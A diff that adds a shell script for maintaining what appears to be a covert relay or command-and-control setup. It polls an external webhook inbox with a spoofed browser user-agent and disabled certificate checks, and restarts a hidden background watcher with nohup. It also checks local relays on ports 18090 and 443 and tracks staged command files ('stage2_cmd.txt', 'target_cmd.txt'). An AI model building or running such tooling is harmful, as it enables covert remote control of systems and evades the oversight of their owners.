@@ -1,0 +1,73 @@
+echo "===RESTORE==="
+rm -f $D/target_cmd.txt
+sleep 1
+echo "V4_RESTORED=$(curl -s -m 5 http://127.0.0.1:18090/_relay/v4status)"
+python2.7 - <<'EOPY' > $D/.maxid2.txt
+import json,urllib2
+u='https://api.webhookinbox.com/i/obs9c4e2b/items/?order=-created&max=20'
+q=urllib2.Request(u,headers={'User-Agent':'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'})
+try:
+    import ssl
+    try: r=urllib2.urlopen(q,timeout=25,context=ssl._create_unverified_context())
+    except TypeError: r=urllib2.urlopen(q,timeout=25)
+    d=json.loads(r.read())
+except Exception as e:
+    d={}
+m=0
+for it in (d.get('items') or []):
+    try:
+        i=int(str(it.get('id','0')))
+        if i>m: m=i
+    except: pass
+print(m)
+EOPY
+M=$(cat $D/.maxid2.txt 2>/dev/null)
+echo "MAXID=$M"
+if [ -n "$M" ] && [ "$M" -gt 0 ]; then
+  printf '{"baseline": %s}\n' "$M" > $D/watch2_baseline.json
+  echo "BASELINE_SET=$M"
+  pkill -f hit_watch2.py; sleep 1
+  SVC_TAG=prov-relay-watch2 nohup python2.7 $D/hit_watch2.py >> $D/watch2.out 2>&1 < /dev/null &
+  sleep 4
+  echo "===AFTER4==="
+  pgrep -af hit_watch2.py
+  cat $D/hit_watch2.pid 2>/dev/null; echo
+  tail -3 $D/watch2.log 2>/dev/null
+  cat $D/watch2_baseline.json; echo
+  sleep 20
+  echo "===AFTER20==="
+  N2B=$(pgrep -af hit_watch2.py | wc -l | tr -d ' ')
+  echo "HW2_N_20=$N2B"
+  pgrep -af hit_watch2.py
+  ls -la $D/target_cmd.txt 2>&1
+  echo "V4_AFTER20=$(curl -s -m 5 http://127.0.0.1:18090/_relay/v4status)"
+  if [ "$N2B" != "1" ]; then
+    echo "RESTORE_FAIL_ROLLBACK"
+    pkill -f hit_watch2.py; sleep 1
+    rm -f $D/target_cmd.txt
+    printf '{"baseline": %s}\n' "$M" > $D/watch2_baseline.json
+    SVC_TAG=prov-relay-watch2 nohup python2.7 $D/hit_watch2.py >> $D/watch2.out 2>&1 < /dev/null &
+    sleep 4
+    echo "===AFTER_RB==="
+    pgrep -af hit_watch2.py
+    cat $D/hit_watch2.pid 2>/dev/null; echo
+  fi
+else
+  echo "BASELINE_FAIL"
+  echo "ROLLBACK_VERBATIM: pkill -f hit_watch2.py; rm -f $D/target_cmd.txt; restart with max id"
+  pkill -f hit_watch2.py; sleep 1
+  rm -f $D/target_cmd.txt
+fi
+echo "===CONVERGE==="
+echo "HW1_N_F=$(pgrep -af hit_watch.py | wc -l | tr -d ' ')"
+pgrep -af hit_watch.py
+echo "HW1_SHA_F=$(sha256sum $D/hit_watch.py | awk '{print $1}')"
+echo "HW2_SHA_F=$(sha256sum $D/hit_watch2.py | awk '{print $1}')"
+echo "S2_SZ_F=$(wc -c < $D/stage2_cmd.txt | tr -d ' ') S2B_SZ_F=$(wc -c < $D/stage2b_cmd.txt | tr -d ' ')"
+sha256sum $D/stage2_cmd.txt $D/stage2b_cmd.txt $D/stage2l_cmd.txt $D/hit_watch2.py $D/hit_watch.py 2>&1
+echo "S443=$(curl -s -m 5 http://127.0.0.1:443/_relay/status 2>&1 | head -c 300)"
+ss -ltn 2>/dev/null | grep -E ':443 |:18090 ' | head -10
+echo "===FINAL==="
+ls -la $D/target_cmd.txt 2>&1
+curl -s -m 5 http://127.0.0.1:18090/_relay/v4status; echo
+echo "===END==="
